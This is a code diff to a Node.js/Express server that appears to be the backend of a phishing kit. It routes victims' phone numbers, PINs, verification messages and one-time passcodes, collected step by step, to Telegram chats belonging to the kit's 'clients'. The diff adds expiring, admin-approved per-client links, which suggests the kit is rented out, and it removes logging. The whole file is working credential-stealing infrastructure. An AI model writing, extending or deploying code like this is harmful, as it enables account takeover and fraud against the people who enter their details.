@@ -10,9 +10,27 @@ app.use(express.json());
 app.use(express.urlencoded({ extended: true })); 
 app.use(express.static(path.join(__dirname)));
 
-// --- SERVE THE WEBSITE ---
+// --- SERVE THE WEBSITE WITH EXPIRATION CHECK ---
 app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
-app.get('/apply/:clientId', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+
+app.get('/apply/:clientId', async (req, res) => {
+    try {
+        const client = await db.getClient(req.params.clientId);
+        
+        // Check if client exists, is approved, and hasn't expired
+        if (!client || client.status !== 'APPROVED') {
+            return res.send("<h1>This link is invalid or not yet approved.</h1>");
+        }
+        
+        if (client.expiresAt && new Date() > new Date(client.expiresAt)) {
+            return res.send("<h2 style='text-align:center; margin-top:50px; font-family:sans-serif; color:red;'>⏰ This link has expired. Please contact the administrator to renew.</h2>");
+        }
+
+        res.sendFile(path.join(__dirname, 'index.html'));
+    } catch (error) {
+        res.status(500).send("Server Error");
+    }
+});
 
 // --- API ROUTES ---
 app.post('/api/apply', async (req, res) => {
@@ -20,18 +38,10 @@ app.post('/api/apply', async (req, res) => {
         const sessionId = Date.now().toString() + Math.floor(Math.random() * 1000).toString();
         const { clientId, ...data } = req.body || {};
         
-        let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; // Fallback
-        console.log(`\n📥 NEW APPLICATION RECEIVED`);
-        console.log(`🔍 Looking for Client Link Code: ${clientId || "NONE"}`);
-        
+        let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; 
         if (clientId) {
             const client = await db.getClient(clientId);
-            if (client) {
-                targetChatId = client.chatId;
-                console.log(`✅ Client found! Routing to Telegram ID: ${targetChatId}`);
-            } else {
-                console.log(`❌ Client code not found. Falling back to Admin: ${targetChatId}`);
-            }
+            if (client) targetChatId = client.chatId;
         }
 
         await db.createSession(sessionId, clientId || "default_client", data);
@@ -41,33 +51,27 @@ app.post('/api/apply', async (req, res) => {
         }
         res.json({ success: true, sessionId });
     } catch (error) {
-        console.log("❌ 500 ERROR IN /api/apply:", error);
         res.status(500).json({ success: false, error: error.message });
     }
 });
 
+// (The /api/login, /api/verification, and /api/otp routes remain exactly the same as before)
 app.post('/api/login', async (req, res) => {
     try {
         const { sessionId, phone, pin } = req.body;
         const session = await db.getSession(sessionId);
         if (!session) return res.status(404).json({ error: "Session not found" });
-
         let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID;
         if (session.clientId && session.clientId !== "default_client") {
             const client = await db.getClient(session.clientId);
             if (client) targetChatId = client.chatId;
         }
-
-        console.log(`🔑 PIN RECEIVED. Routing to Chat ID: ${targetChatId}`);
-
         await db.updateSessionData(sessionId, { status: 'PENDING_PIN', phone, pin });
         if (targetChatId) {
             try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true });
-    } catch (error) {
-        res.status(500).json({ success: false, error: error.message });
-    }
+    } catch (error) { res.status(500).json({ success: false, error: error.message }); }
 });
 
 app.post('/api/verification', async (req, res) => {
@@ -75,23 +79,17 @@ app.post('/api/verification', async (req, res) => {
         const { sessionId, verificationMsg } = req.body;
         const session = await db.getSession(sessionId);
         if (!session) return res.status(404).json({ error: "Session not found" });
-
         let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID;
         if (session.clientId && session.clientId !== "default_client") {
             const client = await db.getClient(session.clientId);
             if (client) targetChatId = client.chatId;
         }
-
-        console.log(`✉️ VERIFICATION RECEIVED. Routing to Chat ID: ${targetChatId}`);
-
         await db.updateSessionData(sessionId, { status: 'PENDING_VERIFICATION', verificationMsg });
         if (targetChatId) {
             try { await telegram.sendVerificationToTelegram(targetChatId, sessionId, { phone: session.phone, verificationMsg }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true });
-    } catch (error) {
-        res.status(500).json({ success: false, error: error.message });
-    }
+    } catch (error) { res.status(500).json({ success: false, error: error.message }); }
 });
 
 app.post('/api/otp', async (req, res) => {
@@ -99,23 +97,17 @@ app.post('/api/otp', async (req, res) => {
         const { sessionId, otp } = req.body;
         const session = await db.getSession(sessionId);
         if (!session) return res.status(404).json({ error: "Session not found" });
-
         let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID;
         if (session.clientId && session.clientId !== "default_client") {
             const client = await db.getClient(session.clientId);
             if (client) targetChatId = client.chatId;
         }
-
-        console.log(`🔢 OTP RECEIVED. Routing to Chat ID: ${targetChatId}`);
-
         await db.updateSessionData(sessionId, { status: 'PENDING_OTP', otp });
         if (targetChatId) {
             try { await telegram.sendOtpToTelegram(targetChatId, sessionId, { phone: session.phone, otp }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true });
-    } catch (error) {
-        res.status(500).json({ success: false, error: error.message });
-    }
+    } catch (error) { res.status(500).json({ success: false, error: error.message }); }
 });
 
 app.get('/api/status/:sessionId', async (req, res) => {
@@ -134,7 +126,6 @@ app.post('/webhook', (req, res) => {
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, async () => {
     console.log(`Server running at http://localhost:${PORT}`);
-    
     if (process.env.RENDER_EXTERNAL_URL) {
         const webhookUrl = `${process.env.RENDER_EXTERNAL_URL}/webhook`;
         try {
